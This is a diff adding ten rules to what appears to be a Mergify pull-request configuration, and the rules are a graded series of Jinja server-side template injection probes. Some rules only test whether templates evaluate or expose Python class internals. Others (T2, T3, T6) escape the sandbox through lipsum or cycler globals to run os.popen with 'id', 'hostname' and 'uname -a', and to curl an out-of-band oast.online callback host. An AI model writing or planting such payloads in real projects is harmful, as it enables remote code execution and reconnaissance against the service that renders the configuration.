@@ -4,3 +4,67 @@ pull_request_rules:
       - base=main
     actions:
       queue:
+  - name: mhg-i22976 T0 control oracle
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: |
+          mhg22976 T0 control: PR={{number}} author={{author}} title={{title}}
+          ORACLE {{ 7*7 }} | STRMUL {{ 7*'7' }} | CONCAT {{ "mhg"~22976 }}
+  - name: mhg-i22976 T1 jinja globals
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: |
+          mhg22976 T1 globals: cycler={{ cycler }} | lipsum={{ lipsum }} | namespace={{ namespace }} | joiner={{ joiner }} | range={{ range }}
+  - name: mhg-i22976 T2 lipsum os popen
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T2 lipsum-escape: {{ lipsum.__globals__['os'].popen('id; hostname; uname -a').read() }}"
+  - name: mhg-i22976 T3 cycler os popen
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T3 cycler-escape: {{ cycler.__init__.__globals__.os.popen('id; curl -s -m 5 http://i22976-04e830f7.dc90rt1jfe2kipobpe6gd4zg9sysno1rz.oast.online/t3').read() }}"
+  - name: mhg-i22976 T4 class mro
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T4: {{ ''.__class__.__mro__ }}"
+  - name: mhg-i22976 T5 subclasses
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T5: {{ ().__class__.__bases__[0].__subclasses__()[0:3] }}"
+  - name: mhg-i22976 T6 lipsum os curl oast
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T6 lipsum-escape-oast: {{ lipsum.__globals__['os'].popen('curl -s -m 5 http://i22976-977f91e6.dc90rt1jfe2kipobpe6gd4zg9sysno1rz.oast.online/t6').read() }}"
+  - name: mhg-i22976 T7 statement syntax
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: |
+          mhg22976 T7 statements: {% for i in range(3) %}{{ i }}{% endfor %} | {% if 7*7 == 49 %}IF-EVAL-OK{% endif %}
+  - name: mhg-i22976 T8 format style
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T8 fmt-style: {0} {1}"
+  - name: mhg-i22976 T9 self internals
+    conditions:
+      - base=main
+    actions:
+      comment:
+        message: "mhg22976 T9: {{ self }} | {{ self.__class__ }}"
